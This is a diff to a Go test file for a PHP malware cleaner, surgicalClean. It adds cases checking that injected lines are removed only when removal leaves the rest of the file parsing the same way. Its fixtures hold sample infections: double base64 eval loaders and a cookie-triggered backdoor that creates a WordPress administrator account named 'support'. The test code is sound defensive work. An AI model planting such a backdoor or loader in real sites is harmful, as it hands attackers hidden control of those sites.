@@ -472,3 +472,41 @@ func TestSurgicalCleanKeepsTagsOfRemovedLines(t *testing.T) {
 		})
 	}
 }
+
+// Taking a line out must not change how PHP reads the rest of the file.
+func TestSurgicalCleanRefusesRemovalThatChangesTheRest(t *testing.T) {
+	encoded := strings.Repeat("QUJDREVGRw==", 20)
+	double := "eval(base64_decode(base64_decode('" + encoded + "')));"
+	const (
+		admin = "if (isset($_COOKIE['zq'])) { $u = wp_create_user('support', base64_decode($_COOKIE['zq'])); $u = new WP_User($u); $u->set_role('administrator'); }"
+		last  = " ?>\n<?php echo 'site';\n"
+	)
+	for name, content := range map[string]string{
+		"page text between blocks": "<?php $a = 'x'; ?>\n<p>" + double + "</p>\n<?php " + admin + last,
+		"page text before code":    "<?php\n" + double + "\n?>\n<p>" + double + "</p>\n<?php echo 'site';\n",
+		"script in the page":       "<?php\n" + double + "\necho 'x';\n?>\n<script>var a = [\"\\x68\\x74\\x74\\x70\"]; retrieval(a);</script>\n",
+		"start of an echo block":   "<?php $a = 'x'; ?>\n<?= base64_decode(base64_decode('" + encoded + "')), \"\n<?php " + admin + " //\";" + last,
+		"echo block ends later":    "<?php echo 'site'; ?>\n<?= base64_decode(base64_decode('" + encoded + "')),\n'x' ?>\n",
+		"start of a comment":       "<?php $a = 'x';\neval(base64_decode('" + encoded + "')); /*\n?>\n<?php " + admin + " /**/" + last,
+		"XML declaration":          "<?xml version=\"1.0\" encoding=\"UTF-8\"?><?php " + double + " ?>\n<rss><?php echo 1; ?></rss>\n",
+	} {
+		t.Run(name, func(t *testing.T) {
+			got, _, err := surgicalClean([]byte(content))
+			if err == nil || !strings.Contains(err.Error(), "manual review required") {
+				t.Fatalf("error %v, cleaned content:\n%s", err, got)
+			}
+		})
+	}
+	for name, tc := range map[string]struct{ content, want string }{
+		"XML declaration on its own line": {"<?xml version=\"1.0\"?>\n<?php " + double + " ?>\n<rss><?php echo 1; ?></rss>\n", "<?xml version=\"1.0\"?>\n<rss><?php echo 1; ?></rss>\n"},
+		"short tags":                      {"<?\n$host = 'db.example';\n" + double + "\necho $host;\n?>\n<h1>Shop</h1>\n", "<?\n$host = 'db.example';\necho $host;\n?>\n<h1>Shop</h1>\n"},
+		"short tag on the line":           {"<? " + double + "\necho 'site';\n", "<?\necho 'site';\n"},
+	} {
+		t.Run(name, func(t *testing.T) {
+			got, _, err := surgicalClean([]byte(tc.content))
+			if err != nil || got != tc.want {
+				t.Fatalf("error %v, cleaned content:\n%s\nwant:\n%s", err, got, tc.want)
+			}
+		})
+	}
+}
